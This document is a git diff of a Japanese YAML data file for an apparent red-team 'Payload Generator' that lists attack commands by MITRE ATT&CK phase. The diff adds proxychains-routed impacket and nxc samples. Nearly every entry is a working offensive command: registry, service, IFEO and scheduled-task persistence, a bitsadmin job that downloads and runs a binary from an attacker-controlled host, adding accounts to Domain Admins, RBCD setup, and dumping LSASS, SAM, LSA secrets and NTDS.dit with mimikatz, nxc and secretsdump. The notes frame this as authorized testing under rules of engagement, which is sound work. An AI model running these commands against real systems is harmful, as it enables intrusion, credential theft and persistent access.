@@ -1,14 +1,16 @@
-# Payload Generator v0.4.0 — 表示payloadコマンド類（表示データ正本・実コマンド見本・Windows専用）
+# Payload Generator v0.4.0 — 表示payloadコマンド類（表示データ正本・実コマンド見本・Windows/AD＋プロキシチェーン経由Linux/Python）
 # 正データ: src/data/payload-commands.yaml（表示内容の編集元）
 # 参照データ: src/data/attack-catalog.json（技法ID・英語名・日本語名の照合元）
-# 収録: 18フェーズのうち見本あり15フェーズ（3〜17） / 124エントリ / 276見本
+# 収録: 18フェーズのうち見本あり15フェーズ（3〜17） / 129エントリ / 329見本
 # ビルド: python3 tools/package.py（dist/site/index.html を生成・検証）
 # 形式: YAML (PyYAML 6.0.1 の SafeLoader で参照・requirements.txt に記載)
-# 参考リンク: 各エントリに MITRE ATT&CK / Atomic Red Team / OCD AD Mindmap / 公開資料（LOLBAS・HackTricks 等）の URL を 1〜4 件付与
+# 参考リンク: 各エントリに MITRE ATT&CK / Atomic Red Team / OCD AD Mindmap / 公開資料（LOLBAS・HackTricks・The Hacker Recipes 等）の URL を 1〜4 件付与
 # 技法の表示名は attack-catalog.json の名称を優先し、ja名はカタログから ID で参照する。
 # technique_name は attack-catalog.json の Enterprise 英語名と完全一致させる（ビルドで検証）。
 # ラベル接頭辞: 【高リスク】重大な影響・検知対象、【要管理者】管理者権限前提、【非推奨】旧式・高検知、【ROE必須】事前承認必須、
 #   【要確認】環境・バージョン・ツール依存で未確認。フェーズ17 Impactは注記のみでコマンド例を載せない。
+
+
 
 
 
@@ -283,6 +285,8 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1053.005/T1053.005.md
       - label: 'LOLBAS: schtasks.exe'
         url: https://lolbas-project.github.io/lolbas/Binaries/Schtasks/
+      - label: 'Orange Cyberdefense AD Mindmap: lat_move.md'
+        url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/lat_move.md
     samples:
       - type: cmd
         id: 06-01
@@ -304,6 +308,10 @@ entries:
         id: 06-05
         label: PowerShellでタスク登録
         text: powershell.exe -nop -c "Register-ScheduledTask -TaskName ProductUpdateCheck -Action (New-ScheduledTaskAction -Execute 'C:\Windows\Temp\product.exe') -Trigger (New-ScheduledTaskTrigger -AtLogOn) -RunLevel Highest"
+      - type: cmd
+        id: 06-06
+        label: 【高リスク】atexec.pyでタスク経由実行（置換必須）
+        text: proxychains4 atexec.py {{DOMAIN}}/{{USER}}:'<PASSWORD>'@{{RHOST}} "cmd.exe /c whoami"
   - phase: 6
     technique: T1098
     technique_name: Account Manipulation
@@ -316,17 +324,21 @@ entries:
         url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/acl.md
     samples:
       - type: cmd
-        id: 06-06
+        id: 06-07
         label: 【高リスク】管理グループへユーザー追加
         text: net localgroup administrators backuser /add
       - type: cmd
-        id: 06-07
+        id: 06-08
         label: 【高リスク】ドメイン管理者グループへ追加
         text: net group "Domain Admins" {{USER}} /add /domain
       - type: note
-        id: 06-08
+        id: 06-09
         label: 【ROE必須】ACL操作によるグループ追加の前提
         text: GenericAll・GenericWrite・WriteDACL などの ACL 誤設定があると、正規ユーザーを Domain Admins 等へ追加できる。変更前にグループの既存メンバーを記録し、対象グループ・アカウント・目的を ROE で限定して実行する。検証後は追加したメンバーを削除し、イベントログ（4728 等）とグループ構成を確認する。
+      - type: cmd
+        id: 06-10
+        label: 【要確認】pywhiskerでKey Credentialを列挙（置換必須）
+        text: proxychains4 pywhisker.py -d {{DOMAIN}} -u {{USER}} -p '<PASSWORD>' --target <TARGET_ACCOUNT> --action list
   - phase: 6
     technique: T1136.001
     technique_name: Local Account
@@ -337,9 +349,32 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1136.001/T1136.001.md
     samples:
       - type: cmd
-        id: 06-09
+        id: 06-11
         label: 【高リスク】ローカルユーザー追加（対話入力）
         text: net user backuser * /add
+  - phase: 6
+    technique: T1136.002
+    technique_name: Domain Account
+    references:
+      - label: MITRE ATT&CK T1136.002
+        url: https://attack.mitre.org/techniques/T1136/002/
+      - label: Atomic Red Team T1136.002
+        url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1136.002/T1136.002.md
+      - label: 'Orange Cyberdefense AD Mindmap: delegation.md'
+        url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/delegation.md
+    samples:
+      - type: cmd
+        id: 06-12
+        label: 【高リスク】addcomputer.pyでコンピューターアカウント作成（置換必須）
+        text: proxychains4 addcomputer.py -computer-name '<COMPUTER_NAME>$' -computer-pass '<COMPUTER_PASS>' -dc-host {{RHOST}} -domain-netbios {{DOMAIN}} {{DOMAIN}}/{{USER}}:'<PASSWORD>'
+      - type: cmd
+        id: 06-13
+        label: 【高リスク】rbcd.pyでRBCDを設定（置換必須）
+        text: proxychains4 rbcd.py -delegate-from '<COMPUTER_NAME>$' -delegate-to '<TARGET_HOST>$' -dc-ip {{RHOST}} -action write -hashes :<NTLM_HASH> {{DOMAIN}}/<TARGET_HOST>$
+      - type: note
+        id: 06-14
+        label: 【ROE必須】Domain AccountとRBCDの前提と後始末
+        text: addcomputer.py で作成したコンピューターアカウントや msDS-AllowedToActOnBehalfOfOtherIdentity の変更は、RBCD により対象サービスへ成りすませる。検証前に作成するコンピューター名・対象アカウント・ハッシュの入手経路を ROE で限定し、認証ログとディレクトリ変更を記録する。検証後は作成したコンピューターアカウントと RBCD 設定を削除し、必要に応じてパスワード変更を推奨する。
   - phase: 6
     technique: T1197
     technique_name: BITS Jobs
@@ -350,11 +385,11 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1197/T1197.md
     samples:
       - type: cmd
-        id: 06-10
+        id: 06-15
         label: 【高リスク】BITSジョブで実行を予約
         text: cmd.exe /c "bitsadmin.exe /create ProductSync & bitsadmin.exe /addfile ProductSync http://{{LHOST}}:{{LPORT}}/product.exe C:\Windows\Temp\product.exe & bitsadmin.exe /setnotifycmdline ProductSync C:\Windows\Temp\product.exe NULL & bitsadmin.exe /resume ProductSync"
       - type: note
-        id: 06-11
+        id: 06-16
         label: 【ROE必須】BITSジョブの仕組みと削除
         text: BITSジョブはユーザー権限で作成でき、ジョブ情報はBITSデータベースに保存され再起動後も最大90日間保持される。通知コマンドはダウンロード完了時やエラー時に実行されるため、検証ではジョブ名・URL・通知先を記録する。終了後は bitsadmin /complete ProductSync または /reset でジョブを削除し、保存されたファイルを消去する。
   - phase: 6
@@ -367,11 +402,11 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1505.003/T1505.003.md
     samples:
       - type: note
-        id: 06-12
+        id: 06-17
         label: 【高リスク】Web Shell配置の前提と検知
         text: Web ShellはIIS/ASP.NET、PHP、Javaサーバーなど対象構成の実行権限と書き込み可能パスを確認し、ROEで許可された検証環境に限定する。ファイル名・ハッシュ・配置時刻と削除手順を事前に記録し、WebログとEDRの検知を確認する。検証後は作成したファイルと関連プロセスを残さず削除する。
       - type: cmd
-        id: 06-13
+        id: 06-18
         label: 【要確認】IISルートの新規スクリプト確認
         text: powershell.exe -nop -c "Get-ChildItem C:\inetpub\wwwroot\* -Recurse -Include *.aspx,*.asp,*.php,*.jsp | Sort-Object LastWriteTime -Descending | Select-Object -First 20 FullName,LastWriteTime"
   - phase: 6
@@ -384,15 +419,15 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1543.003/T1543.003.md
     samples:
       - type: cmd
-        id: 06-14
+        id: 06-19
         label: 【高リスク】サービス新規作成（要管理者）
         text: sc create ProductSync binPath= "C:\Windows\Temp\product.exe" start= auto
       - type: cmd
-        id: 06-15
+        id: 06-20
         label: サービス開始
         text: sc start ProductSync
       - type: cmd
-        id: 06-16
+        id: 06-21
         label: 【高リスク】作成済みサービスの設定変更
         text: sc config ProductSync binPath= "C:\Windows\Temp\product.exe"
   - phase: 6
@@ -405,7 +440,7 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1546.003/T1546.003.md
     samples:
       - type: note
-        id: 06-17
+        id: 06-22
         label: 【高リスク】WMIイベント永続化
         text: 'WMI永続化はroot\subscriptionへ__EventFilter（トリガー）、CommandLineEventConsumer（実行）、__FilterToConsumerBinding（関連付け）を登録する。Windows PowerShell 5.1での例:
 
@@ -426,11 +461,11 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1546.008/T1546.008.md
     samples:
       - type: note
-        id: 06-18
+        id: 06-23
         label: 【高リスク】アクセシビリティ機能の差替え
         text: sethc.exe・utilman.exe・osk.exe・magnify.exe等のアクセシビリティ機能を、管理者権限でバックアップ後に差し替えるかIFEOでデバッガーを登録し、ログオン画面からの実行を検証する。誤設定で復旧が困難になるため、対象ホスト・時間帯・復元手順をROEで明記し、検証後は即時に元へ戻す。
       - type: cmd
-        id: 06-19
+        id: 06-24
         label: utilmanのIFEO登録確認
         text: reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\utilman.exe"
   - phase: 6
@@ -443,7 +478,7 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1546.012/T1546.012.md
     samples:
       - type: cmd
-        id: 06-20
+        id: 06-25
         label: 【高リスク】IFEOでsethcにデバッガー登録
         text: reg add "HKLM\Software\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exe" /v Debugger /d "C:\Windows\Temp\product.exe" /f
   - phase: 6
@@ -456,11 +491,11 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1546.013/T1546.013.md
     samples:
       - type: cmd
-        id: 06-21
+        id: 06-26
         label: 【高リスク】PowerShellプロファイルへ追記
         text: powershell.exe -nop -c "New-Item -ItemType Directory -Force -Path (Split-Path $PROFILE) | Out-Null; Add-Content -Path $PROFILE -Value 'Start-Process C:\Windows\Temp\product.exe'"
       - type: note
-        id: 06-22
+        id: 06-27
         label: PowerShellプロファイル永続化の前提
         text: PowerShellプロファイルは通常 %USERPROFILE%\Documents\WindowsPowerShell\profile.ps1 などに置かれ、PowerShell起動時に読み込まれる。-NoProfile 指定時は読み込まれないため、検証では対象ユーザーとプロファイルパスを確認し、既存内容をバックアップして検証後に追記行を削除する。
   - phase: 6
@@ -473,11 +508,11 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1546.015/T1546.015.md
     samples:
       - type: cmd
-        id: 06-23
+        id: 06-28
         label: 【高リスク】COM CLSIDハイジャック登録（置換必須）
         text: reg add "HKCU\Software\Classes\CLSID\<CLSID>\InprocServer32" /ve /d "C:\Windows\Temp\product.dll" /f
       - type: note
-        id: 06-24
+        id: 06-29
         label: COMハイジャック検証の前提
         text: COMハイジャックは、対象プロセスが読み込むCLSIDのInprocServer32をHKCU側で上書きし、正規DLLの代わりに任意DLLを読み込ませる。HKCU\Software\Classes\CLSIDの既存キーとプロセス起動時の読み込みを確認し、検証後は作成したキーを削除して元の動作を確認する。
   - phase: 6
@@ -490,19 +525,19 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1547.001/T1547.001.md
     samples:
       - type: cmd
-        id: 06-25
+        id: 06-30
         label: HKCU Run登録
         text: reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v ProductSync /t REG_SZ /d "C:\Windows\Temp\product.exe" /f
       - type: cmd
-        id: 06-26
+        id: 06-31
         label: 【高リスク】HKLM Runキー登録（要管理者）
         text: reg add "HKLM\Software\Microsoft\Windows\CurrentVersion\Run" /v ProductSync /t REG_SZ /d "C:\Windows\Temp\product.exe" /f
       - type: cmd
-        id: 06-27
+        id: 06-32
         label: RunOnce登録
         text: reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\RunOnce" /v ProductSync /t REG_SZ /d "C:\Windows\Temp\product.exe" /f
       - type: cmd
-        id: 06-28
+        id: 06-33
         label: スタートアップフォルダへ配置
         text: copy /y "%TEMP%\product.exe" "%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup\"
   - phase: 6
@@ -515,7 +550,7 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1547.009/T1547.009.md
     samples:
       - type: note
-        id: 06-29
+        id: 06-34
         label: 既存.lnkのリンク先差し替え
         text: '既存のショートカット（.lnk）のTargetPathを実行ファイルへ変更する。例: $s=New-Object -ComObject WScript.Shell; $l=$s.CreateShortcut(''C:\Users\Public\Desktop\app.lnk''); $l.TargetPath=''C:\Windows\Temp\product.exe''; $l.Save()。利用者の起動時に実行されるため、検証後は元のTargetPathへ戻す。'
   - phase: 7
@@ -981,6 +1016,8 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1069.002/T1069.002.md
       - label: 'HackTricks: Pentesting LDAP'
         url: https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-ldap.html
+      - label: 'Orange Cyberdefense AD Mindmap: authenticated.md'
+        url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/authenticated.md
     samples:
       - type: cmd
         id: 10-15
@@ -990,6 +1027,10 @@ entries:
         id: 10-16
         label: ドメイングループ探索の前提
         text: ドメイン参加ホストと認証済みドメインアカウントが必要で、net group /domainはDCへの問い合わせを行う。RSATのGet-ADGroupやLDAPクエリではグループ種別・メンバー数・入れ子関係も取得できる。収集したグループ情報は権限整理に使い、認証情報は保存しない。
+      - type: cmd
+        id: 10-17
+        label: 【要確認】ldeepでLDAP情報を一括収集（置換必須）
+        text: proxychains4 ldeep ldap -u {{USER}} -p '<PASSWORD>' -d {{DOMAIN}} -s ldap://{{RHOST}} all <OUTPUT_DIR>
   - phase: 10
     technique: T1082
     technique_name: System Information Discovery
@@ -1000,19 +1041,19 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1082/T1082.md
     samples:
       - type: cmd
-        id: 10-17
+        id: 10-18
         label: systeminfo（ファイル保存）
         text: systeminfo > %TEMP%\si.txt
       - type: cmd
-        id: 10-18
+        id: 10-19
         label: OS情報をCIMで取得
         text: powershell.exe -nop -c "Get-CimInstance Win32_OperatingSystem | Select-Object Caption,Version,BuildNumber"
       - type: cmd
-        id: 10-19
+        id: 10-20
         label: Get-ComputerInfoで詳細取得
         text: powershell.exe -nop -c "Get-ComputerInfo | Select-Object OsName,OsVersion,OsHardwareFamily"
       - type: cmd
-        id: 10-20
+        id: 10-21
         label: 適用済み更新プログラムの確認
         text: powershell.exe -nop -c "Get-HotFix | Sort-Object InstalledOn -Descending | Select-Object -First 10 HotFixID,InstalledOn"
   - phase: 10
@@ -1023,15 +1064,21 @@ entries:
         url: https://attack.mitre.org/techniques/T1083/
       - label: Atomic Red Team T1083
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1083/T1083.md
+      - label: 'Orange Cyberdefense AD Mindmap: authenticated.md'
+        url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/authenticated.md
     samples:
       - type: cmd
-        id: 10-21
+        id: 10-22
         label: dirでユーザーディレクトリ一覧
         text: dir /s /b C:\Users
       - type: cmd
-        id: 10-22
+        id: 10-23
         label: Get-ChildItemで再帰一覧
         text: powershell.exe -nop -c "Get-ChildItem C:\Users -Recurse -ErrorAction SilentlyContinue | Select-Object -ExpandProperty FullName"
+      - type: cmd
+        id: 10-24
+        label: 【要確認】nxc spider_plusで共有ファイルを列挙（置換必須）
+        text: proxychains4 nxc smb {{RHOST}} -u {{USER}} -p '<PASSWORD>' -M spider_plus
   - phase: 10
     technique: T1087
     technique_name: Account Discovery
@@ -1040,15 +1087,15 @@ entries:
         url: https://attack.mitre.org/techniques/T1087/
     samples:
       - type: cmd
-        id: 10-23
+        id: 10-25
         label: ローカルアカウント一覧
         text: net user
       - type: cmd
-        id: 10-24
+        id: 10-26
         label: ローカル管理者グループ一覧
         text: net localgroup administrators
       - type: cmd
-        id: 10-25
+        id: 10-27
         label: ドメイン管理者グループ確認（ドメイン前提）
         text: net group "Domain Admins" /domain
   - phase: 10
@@ -1063,21 +1110,29 @@ entries:
         url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/authenticated.md
     samples:
       - type: cmd
-        id: 10-26
+        id: 10-28
         label: ドメインユーザー一覧
         text: net user /domain
       - type: cmd
-        id: 10-27
+        id: 10-29
         label: 【要確認】ドメインアカウント属性の取得
         text: powershell.exe -nop -c "Get-ADUser -Filter * -Properties LockedOut,LastLogonDate | Select-Object SamAccountName,LockedOut,LastLogonDate"
       - type: cmd
-        id: 10-28
+        id: 10-30
         label: 【要確認】SharpHoundでAD情報を収集
         text: SharpHound.exe -c All -d {{DOMAIN}}
       - type: note
-        id: 10-29
+        id: 10-31
         label: SharpHound収集の前提と検知
         text: SharpHound は LDAP・SMB・RPC 等でドメインのユーザー・グループ・セッション・ACL・委任情報を収集し、BloodHound 用の ZIP を生成する。-c All は収集量と認証要求が多く検知されやすいため、ROE で許可されたアカウント・時間帯・収集範囲を確認する。取得した ZIP は内部情報を含むため暗号化保管し、検証後は削除する。
+      - type: cmd
+        id: 10-32
+        label: 【要確認】bloodhound-pythonでAD情報を収集（置換必須）
+        text: proxychains4 bloodhound-python -d {{DOMAIN}} -u {{USER}} -p '<PASSWORD>' -gc {{RHOST}} -c all
+      - type: cmd
+        id: 10-33
+        label: 【要確認】nxcでドメインユーザーを列挙（置換必須）
+        text: proxychains4 nxc smb {{RHOST}} -u {{USER}} -p '<PASSWORD>' --users
   - phase: 10
     technique: T1124
     technique_name: System Time Discovery
@@ -1088,7 +1143,7 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1124/T1124.md
     samples:
       - type: cmd
-        id: 10-30
+        id: 10-34
         label: システム時刻とタイムゾーン確認
         text: powershell.exe -nop -c "Get-Date -Format o; Get-TimeZone | Select-Object Id,DisplayName"
   - phase: 10
@@ -1099,15 +1154,21 @@ entries:
         url: https://attack.mitre.org/techniques/T1135/
       - label: Atomic Red Team T1135
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1135/T1135.md
+      - label: 'Orange Cyberdefense AD Mindmap: authenticated.md'
+        url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/authenticated.md
     samples:
       - type: cmd
-        id: 10-31
+        id: 10-35
         label: ローカル共有の一覧
         text: net share
       - type: cmd
-        id: 10-32
+        id: 10-36
         label: リモートホストの共有一覧
         text: net view \\{{RHOST}}
+      - type: cmd
+        id: 10-37
+        label: 【要確認】nxcでネットワーク共有を列挙（置換必須）
+        text: proxychains4 nxc smb {{RHOST}} -u {{USER}} -p '<PASSWORD>' --shares
   - phase: 10
     technique: T1201
     technique_name: Password Policy Discovery
@@ -1120,25 +1181,29 @@ entries:
         url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/valid_user.md
     samples:
       - type: cmd
-        id: 10-33
+        id: 10-38
         label: ローカルのパスワードポリシー確認
         text: net accounts
       - type: cmd
-        id: 10-34
+        id: 10-39
         label: ドメインのパスワードポリシー確認
         text: net accounts /domain
       - type: note
-        id: 10-35
+        id: 10-40
         label: パスワードポリシー探索の観点
         text: ロックアウト閾値・観測ウィンドウ・パスワード最小長と履歴を確認し、総当たりやスプレー検証の可否を判断する。ドメインの既定ポリシーとFine-Grained Password Policyでは結果が異なるため、対象ドメインとアカウントをROEで限定し、閾値を超える試行は行わない。
       - type: cmd
-        id: 10-36
+        id: 10-41
         label: 【要確認】既定ドメインパスワードポリシー取得
         text: powershell.exe -nop -c "Get-ADDefaultDomainPasswordPolicy | Select-Object MinPasswordLength,LockoutThreshold,LockoutDuration,LockoutObservationWindow"
       - type: cmd
-        id: 10-37
+        id: 10-42
         label: 【要確認】Fine-Grainedパスワードポリシー取得
         text: powershell.exe -nop -c "Get-ADFineGrainedPasswordPolicy -Filter * | Select-Object Name,MinPasswordLength,LockoutThreshold"
+      - type: cmd
+        id: 10-43
+        label: 【要確認】nxcでパスワードポリシーを取得（置換必須）
+        text: proxychains4 nxc smb {{RHOST}} -u {{USER}} -p '<PASSWORD>' --pass-pol
   - phase: 10
     technique: T1217
     technique_name: Browser Information Discovery
@@ -1149,15 +1214,15 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1217/T1217.md
     samples:
       - type: cmd
-        id: 10-38
+        id: 10-44
         label: ブラウザー履歴・保存ファイルの探索
         text: powershell.exe -nop -c "Get-ChildItem \"$env:LOCALAPPDATA\Google\Chrome\User Data\" -Recurse -Include History,Bookmarks,'Login Data' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty FullName"
       - type: cmd
-        id: 10-39
+        id: 10-45
         label: Edgeの履歴・保存ファイル探索
         text: powershell.exe -nop -c "Get-ChildItem \"$env:LOCALAPPDATA\Microsoft\Edge\User Data\" -Recurse -Include History,Bookmarks,'Login Data' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty FullName"
       - type: cmd
-        id: 10-40
+        id: 10-46
         label: Firefoxのプロファイルと保存ファイル探索
         text: powershell.exe -nop -c "Get-ChildItem \"$env:APPDATA\Mozilla\Firefox\Profiles\" -Recurse -Include logins.json,key4.db,cookies.sqlite,places.sqlite -ErrorAction SilentlyContinue | Select-Object FullName,Length"
   - phase: 10
@@ -1172,17 +1237,21 @@ entries:
         url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/trusts.md
     samples:
       - type: cmd
-        id: 10-41
+        id: 10-47
         label: ドメイントラスト一覧をnltestで確認
         text: nltest /domain_trusts
       - type: cmd
-        id: 10-42
+        id: 10-48
         label: 【要確認】ADトラスト情報の取得
         text: powershell.exe -nop -c "Get-ADTrust -Filter * | Select-Object Name,Direction,TrustType"
       - type: cmd
-        id: 10-43
+        id: 10-49
         label: ドメイントラストを.NETで列挙
         text: powershell.exe -nop -c "([System.DirectoryServices.ActiveDirectory.Domain]::GetCurrentDomain()).GetAllTrustRelationships() | Select-Object SourceName,TargetName,TrustDirection,TrustType"
+      - type: cmd
+        id: 10-50
+        label: 【要確認】lookupsid.pyでドメインSIDを列挙（置換必須）
+        text: proxychains4 lookupsid.py -domain-sids {{DOMAIN}}/{{USER}}:'<PASSWORD>'@{{RHOST}}
   - phase: 10
     technique: T1518.001
     technique_name: Security Software Discovery
@@ -1193,19 +1262,19 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1518.001/T1518.001.md
     samples:
       - type: cmd
-        id: 10-44
+        id: 10-51
         label: SecurityCenter2で導入AV製品を確認
         text: powershell.exe -nop -c "Get-CimInstance -Namespace root/SecurityCenter2 -ClassName AntiVirusProduct | Select-Object displayName,productState"
       - type: cmd
-        id: 10-45
+        id: 10-52
         label: Defenderの有効状態を確認
         text: powershell.exe -nop -c "Get-MpComputerStatus | Select-Object AntivirusEnabled,RealTimeProtectionEnabled,AMServiceEnabled"
       - type: cmd
-        id: 10-46
+        id: 10-53
         label: 【要管理者】Defenderの除外設定を確認
         text: powershell.exe -nop -c "Get-MpPreference | Select-Object ExclusionPath,ExclusionProcess,ExclusionExtension"
       - type: note
-        id: 10-47
+        id: 10-54
         label: セキュリティ製品探索の観点
         text: SecurityCenter2は登録されたAV製品のみを返し、EDR・Sysmon・ファイアウォール製品は含まれない。プロセス・サービス・ドライバー・イベントログから検知製品とバージョンを確認し、Defenderの除外設定は権限により取得可否が異なる。検証では検知製品の有無を記録し、製品の無効化や改変は行わない。
   - phase: 10
@@ -1218,11 +1287,11 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1615/T1615.md
     samples:
       - type: cmd
-        id: 10-48
+        id: 10-55
         label: gpresultで適用GPOを確認
         text: gpresult /r
       - type: note
-        id: 10-49
+        id: 10-56
         label: グループポリシー探索の観点
         text: gpresult /rはユーザーとコンピューターに適用されたGPOの要約を表示する。詳細は gpresult /z やRSATのGet-GPOで確認でき、SYSVOLのGPO設定からパスワードポリシー・スクリプト・ソフトウェア配布・権限設定を把握できる。ドメイン参加と認証情報が必要で、取得結果は内部情報として扱う。
   - phase: 10
@@ -1235,11 +1304,11 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1654/T1654.md
     samples:
       - type: cmd
-        id: 10-50
+        id: 10-57
         label: イベントログチャネルの一覧確認
         text: wevtutil el
       - type: note
-        id: 10-51
+        id: 10-58
         label: 監査ログ設定の確認観点
         text: イベントログの有効状態や監査ポリシーは検知可否の判断に使う。wevtutil elでチャネルを確認し、auditpol /get /category:*で監査サブカテゴリの有効化、PowerShellのScriptBlockLogging・ModuleLogging・Transcriptionの設定を確認する。ログの消去や監査設定の変更は行わない。
   - phase: 11
@@ -1621,6 +1690,10 @@ entries:
         id: 13-04
         label: 【高リスク】mimikatzでLSASSログオンパスワード取得
         text: mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" "exit"
+      - type: cmd
+        id: 13-05
+        label: 【高リスク】nxc lsassyでLSASSを取得（置換必須）
+        text: proxychains4 nxc smb {{RHOST}} -u {{USER}} -p '<PASSWORD>' -M lsassy
   - phase: 13
     technique: T1003.002
     technique_name: Security Account Manager
@@ -1635,17 +1708,21 @@ entries:
         url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/admin.md
     samples:
       - type: cmd
-        id: 13-05
+        id: 13-06
         label: 【高リスク】SAMハイブを保存
         text: reg save HKLM\SAM C:\Temp\sam.hive
       - type: cmd
-        id: 13-06
+        id: 13-07
         label: 【高リスク】SYSTEMハイブを保存（解析用）
         text: reg save HKLM\SYSTEM C:\Temp\system.hive
       - type: cmd
-        id: 13-07
+        id: 13-08
         label: 【高リスク】mimikatzでSAMハッシュを取得
         text: mimikatz.exe "privilege::debug" "lsadump::sam" "exit"
+      - type: cmd
+        id: 13-09
+        label: 【高リスク】nxcでSAMハッシュを取得（置換必須）
+        text: proxychains4 nxc smb {{RHOST}} -u {{USER}} -p '<PASSWORD>' --sam
   - phase: 13
     technique: T1003.003
     technique_name: NTDS
@@ -1656,9 +1733,11 @@ entries:
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.003/T1003.003.md
       - label: 'The Hacker Recipes: NTDS secrets'
         url: https://www.thehacker.recipes/ad/movement/credentials/dumping/ntds
+      - label: 'Orange Cyberdefense AD Mindmap: dom_admin.md'
+        url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/dom_admin.md
     samples:
       - type: note
-        id: 13-08
+        id: 13-10
         label: 【高リスク】VSSでNTDS.ditを取得
         text: 'DC上で管理者として実行する。VSSでシャドウコピーを作成し、デバイスパスを確認してNTDS.ditとSYSTEMハイブをコピーする:
 
@@ -1673,6 +1752,10 @@ entries:
           vssadmin delete shadows /shadow={ID} /quiet
 
           シャドウコピーIDはlist shadowsの結果に置き換える。検証後はコピーとシャドウコピーを削除する。'
+      - type: cmd
+        id: 13-11
+        label: 【高リスク】secretsdump.pyでNTDS.ditを解析
+        text: secretsdump.py -ntds NTDS.dit -system SYSTEM -outputfile ntlm-extract
   - phase: 13
     technique: T1003.004
     technique_name: LSA Secrets
@@ -1687,17 +1770,21 @@ entries:
         url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/admin.md
     samples:
       - type: cmd
-        id: 13-09
+        id: 13-12
         label: 【高リスク】SECURITYハイブを保存
         text: reg save HKLM\SECURITY C:\Temp\security.hive /y
       - type: note
-        id: 13-10
+        id: 13-13
         label: 【ROE必須】LSAシークレットの前提と削除
         text: LSAシークレットはHKLM\SECURITY\Policy\Secretsに保存され、サービスアカウントや自動ログオンの資格情報を含む場合がある。SECURITYハイブはSYSTEMハイブと組み合わせてオフライン解析し、取得ファイルは資格情報を含むため暗号化保管して検証後に削除する。SECURITYハイブの取得にはSYSTEM権限が必要な環境がある。対象ホストと保管場所をROEで限定する。
       - type: cmd
-        id: 13-11
+        id: 13-14
         label: 【高リスク】mimikatzでLSAシークレットを取得
         text: mimikatz.exe "privilege::debug" "lsadump::lsa" "exit"
+      - type: cmd
+        id: 13-15
+        label: 【高リスク】nxcでLSAシークレットを取得（置換必須）
+        text: proxychains4 nxc smb {{RHOST}} -u {{USER}} -p '<PASSWORD>' --lsa
   - phase: 13
     technique: T1003.005
     technique_name: Cached Domain Credentials
@@ -1706,11 +1793,17 @@ entries:
         url: https://attack.mitre.org/techniques/T1003/005/
       - label: Atomic Red Team T1003.005
         url: https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.005/T1003.005.md
+      - label: 'Orange Cyberdefense AD Mindmap: admin.md'
+        url: https://github.com/Orange-Cyberdefense/ocd-mindmaps/blob/main/excalimap/mindmap/ad/admin.md
     samples:
       - type: note
-        id: 13-12
+        id: 13-16
         label: 【要確認】キャッシュ済みドメイン資格情報の取得
         text: キャッシュ済みドメイン資格情報はSECURITYハイブのCacheに保存され、オフライン解析でDCC2ハッシュを確認できる。対象ホストが最近ログオンしたドメインアカウントに限られ、SYSTEMハイブとSECURITYハイブの取得にはSYSTEM権限が必要な環境がある。取得データは資格情報を含むため暗号化保管し、検証後は速やかに削除する。
+      - type: cmd
+        id: 13-17
+        label: 【高リスク】secretsdump.pyでキャッシュ済み資格情報を抽出
+        text: secretsdump.py -system SYSTEM.hive -security SECURITY.hive LOCAL
   - phase: 13
     technique: T1003.006
     technique_name: DCSync
@@ -1725,13 +1818,75 @@ entries:
